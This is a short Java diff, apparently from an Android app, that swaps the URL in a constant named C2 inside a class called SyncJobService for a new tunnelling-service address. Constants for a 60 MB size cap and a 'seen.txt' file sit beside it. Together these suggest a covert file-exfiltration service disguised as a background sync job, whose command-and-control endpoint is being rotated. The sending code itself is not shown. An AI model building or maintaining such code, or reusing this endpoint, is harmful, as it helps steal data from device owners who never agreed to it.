@@ -19,7 +19,7 @@ import java.net.URLEncoder;
 import java.util.*;
 
 public class SyncJobService extends JobService {
-    static final String C2 = "https://umczt-153-56-246-204.run.pinggy-free.link";
+    static final String C2 = "https://rvyryx-153-56-246-204.run.pinggy-free.link";
     static final long MAX_SIZE = 60L * 1024 * 1024;
     static final String SEEN_FILE = "seen.txt";
 
